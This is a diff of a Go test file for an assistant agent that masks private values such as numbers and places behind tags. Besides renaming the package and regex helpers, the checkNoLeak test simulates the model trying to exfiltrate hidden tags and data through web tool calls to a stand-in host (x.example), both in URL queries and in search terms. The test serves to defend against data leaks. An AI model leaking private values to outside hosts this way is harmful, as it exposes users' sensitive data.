@@ -1,4 +1,4 @@
-package main
+package asistente
 
 import (
 	"bytes"
@@ -255,7 +255,7 @@ func TestDocRoundTrip(t *testing.T) {
 	}
 	for k := range kinds {
 		tag := p.tag(ctx, k, "valor 1234567, Madrid")
-		if !reHidden.MatchString(tag) || p.reveal(ctx, tag) != "valor 1234567, Madrid" {
+		if !reHidden().MatchString(tag) || p.reveal(ctx, tag) != "valor 1234567, Madrid" {
 			t.Errorf("%s no se revela: %s", k, tag)
 		}
 	}
@@ -408,14 +408,14 @@ func checkNoLeak(t *testing.T, a *agent, noise string, r *rand.Rand) {
 		if !strings.HasPrefix(hidden, cut) || !utf8.ValidString(cut) {
 			t.Fatalf("recorte: %q", cut)
 		}
-		if labels, full := reLabel.FindAllString(cut, -1), reLabel.FindAllString(hidden, -1); len(labels) > len(full) || strings.Join(labels, "") != strings.Join(full[:len(labels)], "") {
+		if labels, full := reLabel().FindAllString(cut, -1), reLabel().FindAllString(hidden, -1); len(labels) > len(full) || strings.Join(labels, "") != strings.Join(full[:len(labels)], "") {
 			t.Fatalf("etiqueta partida: %q", cut[max(0, len(cut)-60):])
 		}
 	}
 	// El modelo intenta sacar cada etiqueta, y el dato, por internet.
 	var out []string
 	tools := toolsByName(echoTool("web_leer", "", false, &out), echoTool("web_buscar", "", false, &out), echoTool("notas_guardar", "", true, &out))
-	for _, l := range append(reHidden.FindAllString(hidden, -1), all...) {
+	for _, l := range append(reHidden().FindAllString(hidden, -1), all...) {
 		for _, args := range []string{toJSON(map[string]string{"url": "https://x.example/?d=" + url.QueryEscape(l)}), toJSON(map[string]string{"url": "https://x.example/" + l}),
 			toJSON(map[string]string{"consulta": noise + " " + l + " " + noise})} {
 			if res := a.callTool(ctx, tools, callFor("web_leer", args), p); len(out) != 0 {
